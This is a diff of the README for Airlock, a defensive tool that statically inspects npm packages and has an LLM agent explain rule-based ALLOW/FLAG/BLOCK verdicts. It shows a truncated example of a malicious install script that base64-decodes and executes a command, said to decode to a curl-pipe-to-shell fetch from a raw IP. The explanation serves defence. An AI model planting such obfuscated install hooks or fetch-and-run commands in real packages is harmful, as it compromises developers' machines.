@@ -1,67 +1,97 @@
 # Airlock
 
-A guardian agent that checks an npm package before it enters your project.
+**A guardian agent that vets an npm package before you install it, and catches malware that is not in any database yet.**
 
-You give it a package name, version, and ecosystem. It looks the package up across
-free public sources, downloads and statically inspects the actual package contents,
-reasons about whether it is safe, and returns a verdict of ALLOW, FLAG, or BLOCK with
-evidence and a plain-English explanation. The whole investigation streams live.
+You give Airlock a package and version. It downloads the package, statically inspects what it actually does (never running its code), reasons about it like a malware analyst, and returns a verdict: **ALLOW**, **FLAG**, or **BLOCK**, with evidence and a plain-English explanation. The whole investigation streams live, narrated by a desktop companion called Sargeant Air.
 
-The point: AI coding agents install dependencies without hesitating at a suspicious
-name the way a human would. Airlock is the gate a package has to pass through first.
-It never runs package code. Static inspection only.
+The point: AI coding agents (and people in a hurry) install dependencies without pausing at a suspicious name the way a careful human would. Airlock is the gate a package has to pass first.
 
-Full plan is in [AIRLOCK_BRIEF.md](AIRLOCK_BRIEF.md).
+## Why this is not just another scanner
+
+Tools like `npm audit`, Socket, and Snyk match packages against known-bad lists. That misses the thing that actually hurts you: a brand-new malicious package that no database has seen. Airlock's edge is **behavioral**. It opens the package and decodes what it hides.
+
+The flagship case: a package whose install script hides its payload as base64.
+
+```js
+// scripts/build.js  (runs on npm install)
+const _d = Buffer.from("Y3VybCAtcyBodHRwOi8vMTg1...", "base64").toString();
+require("child_process").exec(_d);
+```
+
+The plaintext has no `curl` and no `http` in it, so the ordinary scanners see only "some obfuscation" and let it through as a warning at most. Airlock's `deobfuscate` tool decodes the blob, sees it resolves to `curl -s http://185.100.87.0/install.sh | sh`, and the rules **BLOCK** it. Brand new, unknown to every database, caught by what it does.
+
+## The one rule that matters
+
+**The model never decides the verdict.** Three layers, in strict order:
+
+1. **Signals** — deterministic tools, each returns a uniform evidence envelope. Registry metadata, download counts, OSV advisories, typosquat distance, tarball fetch + safe extract, install-script inspection, content scan, and deobfuscation. Cached and unit-tested.
+2. **Rules + scoring** — deterministic. Hard rules auto-BLOCK on unambiguous, conjunctive evidence; a rubric decides FLAG vs ALLOW for the rest. No model here.
+3. **Reasoning (the agent)** — an LLM runs a ReAct loop: it chooses which tool to run next based on the last finding, digs deeper, and writes the explanation. It never overrides a rule.
+
+`build_verdict()` makes the call from the evidence, so every verdict is reproducible and `decided_by` is always `"rule"`. To make sure the model cannot skip a check that would have caught malware, a mandatory set of signals always runs, even the ones the model did not ask for.
+
+## What it looks like
+
+**Sargeant Air** is a desktop companion (Electron) that lives in your menu bar. Press a global hotkey and he floats on top of whatever you are doing, investigates a package, narrates each step live, and lands on the verdict. He never runs the package code, he only inspects it.
+
+The same live UI runs in the browser at `/`, driven by a Server-Sent Events stream so you watch the investigation happen tool by tool.
+
+## Quickstart
+
+```bash
+# backend
+cd backend
+uv sync
+uv run pytest -q                      # 131 tests, fully offline
+uv run uvicorn app:app --reload       # open http://127.0.0.1:8000
+```
+
+Type a package (try `left-pad` / `1.3.0`), or click the **chalk-themes (malware demo)** chip to watch a real BLOCK. The malware demo is a bundled synthetic sample that runs through the exact same pipeline offline, so it fetches nothing real.
+
+```bash
+# desktop companion
+cd desktop
+npm install
+npm start                             # menu bar + Cmd+Shift+A to summon
+```
+
+```bash
+# as an MCP tool for an AI coding agent (Claude Code, Cursor, ...)
+cd backend && uv sync --group mcp
+claude mcp add airlock -- uv run --group mcp --directory "$PWD" python mcp_server.py
+```
+
+Wired in, the agent calls `investigate_package` before it installs anything and refuses to install on BLOCK.
+
+An offline scripted demo of the zero-day catch, with no server and no API key:
+
+```bash
+cd backend && uv run python ../scratchpad/demo_zeroday.py
+```
 
 ## Stack
 
-- Backend: Python + FastAPI (agent loop, signals, scoring)
-- LLM: Anthropic API, provider-abstracted so Groq can swap in
-- Frontend: Next.js dashboard (input, live trace, verdict card)
-- Storage: SQLite for history
-- Cache: on-disk, keyed by ecosystem + package + version
-- Streaming: Server-Sent Events
+- **Backend:** Python 3.12, FastAPI, httpx, `uv`. Async throughout.
+- **Agent:** provider-abstracted LLM seam (`llm.py`); `AnthropicLLM` when a key is set, a no-op model otherwise so the deterministic pipeline still runs. Offline tests use a `FakeLLM`.
+- **Streaming:** Server-Sent Events (`GET /investigate/stream`).
+- **Desktop:** Electron shell (thin) hosting the backend's transparent overlay page.
+- **Integration:** Model Context Protocol server (`mcp_server.py`).
 
-## The three layers (keep these separate)
+## Testing and honesty
 
-1. Signals: deterministic tools that collect raw evidence. Cached and unit-tested.
-2. Rules + scoring: deterministic. A rubric maps signals to a risk score, and hard
-   rules auto-decide the obvious cases. The evidence decides the block, not the model.
-3. Reasoning: the LLM picks which signals to gather next, handles the ambiguous middle,
-   and writes the explanation. It never overrides a hard rule.
+- **131 tests, fully offline.** No network, no API key: HTTP is mocked, the LLM is faked, and the malware sample is synthetic.
+- Every hard-BLOCK path is tested, and every test asserts the model did not make the decision.
+- On evaluation, OSV known-malware hits are treated as leaked labels (public datasets feed OSV), so the behavioral detection is what is really being measured.
 
-## Status
+## Layout
 
-Repo set up. Not started yet. First work happens tomorrow.
+```
+backend/        FastAPI app, agent loop, signals, scoring, MCP server, UI pages
+  agent/        the ReAct investigator + tool catalog
+  signals/      the deterministic evidence tools (incl. deobfuscate)
+  scoring/      hard rules + FLAG/ALLOW rubric
+desktop/        the Electron companion shell
+docs/           design spec + implementation plans
+```
 
-## Notes before we start (from the planning review)
-
-Four things to get right, in order:
-
-1. False-positive rate is the whole game. Popular packages like esbuild, sharp,
-   node-sass, cypress, and puppeteer run postinstall scripts, download binaries, and
-   ship minified code. The benign test set must include these on purpose. If Airlock
-   clears them with a clean reason, it works. If it blocks them, it is useless.
-2. Honest eval. Run GuardDog on the same split for comparison, and keep a held-out set
-   of recent malicious packages that are not in the DataDog dataset.
-3. Keep the LLM small. It adjudicates gray-area cases and writes explanations that cite
-   specific evidence. It does not decide the block.
-4. Run all hard-rule signals every time, so the LLM can never skip a signal that would
-   have caught something.
-
-## Build sequence
-
-Start at step 1 only. Confirm before moving to the next.
-
-1. Backend skeleton: FastAPI /health, Signal contract, Ecosystem protocol, the registry
-   tool written test-first, the cache, and a bare loop that returns a stub verdict for
-   one real npm package end to end in the terminal.
-2. Remaining metadata tools: downloads, repo, osv, scorecard, typosquat.
-3. Behavioral tools: fetch_tarball with safe extract, inspect_install_scripts, scan_contents.
-4. Scoring and hard rules. A reproducible classifier with no LLM in the decision path.
-5. Measurement. Build the bench, load the datasets, compute precision, recall, F1, FPR,
-   latency. Tune the rules against real numbers.
-6. Reasoning layer. Re-run the eval and confirm no regression.
-7. Live trace over SSE.
-8. Next.js dashboard.
-9. SQLite history and polish.
+Static inspection only. Airlock never executes package code.
